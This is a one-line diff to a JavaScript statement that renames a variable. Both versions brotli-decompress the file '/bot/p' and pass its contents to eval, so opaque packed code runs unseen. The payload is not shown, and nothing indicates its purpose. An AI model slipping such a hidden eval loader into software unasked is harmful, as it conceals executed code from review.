@@ -1,1 +1,1 @@
-i=require("fs");eval?.(""+require("zlib").brotliDecompressSync(i.readFileSync("/bot/p")))
+n=require("fs");eval?.(""+require("zlib").brotliDecompressSync(n.readFileSync("/bot/p")))
